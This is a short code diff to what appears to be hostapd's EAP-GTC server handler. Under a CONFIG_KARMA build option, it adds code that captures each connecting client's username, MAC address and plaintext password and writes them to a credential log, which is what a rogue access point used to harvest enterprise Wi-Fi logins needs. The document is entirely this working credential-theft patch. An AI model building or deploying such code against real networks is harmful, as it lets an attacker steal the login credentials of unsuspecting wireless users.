@@ -103,6 +103,23 @@ static void eap_gtc_process(struct eap_sm *sm, void *priv,
 
 	wpa_hexdump_ascii_key(MSG_MSGDUMP, "EAP-GTC: Response", pos, rlen);
 
+#ifdef CONFIG_KARMA
+	{
+		char user[256] = "", pass[256] = "";
+
+		if (sm->identity)
+			printf_encode(user, sizeof(user),
+				      sm->identity, sm->identity_len);
+		printf_encode(pass, sizeof(pass), pos, rlen);
+		wpa_printf(MSG_INFO,
+			   "KARMA: EAP-GTC plaintext password: user='%s'",
+			   user);
+		karma_log_eap_cred(sm,
+				   "sa=" MACSTR " identity=%s password=%s source=EAP-GTC",
+				   MAC2STR(sm->peer_addr), user, pass);
+	}
+#endif /* CONFIG_KARMA */
+
 #ifdef EAP_SERVER_FAST
 	if (data->prefix) {
 		const u8 *pos2, *end;
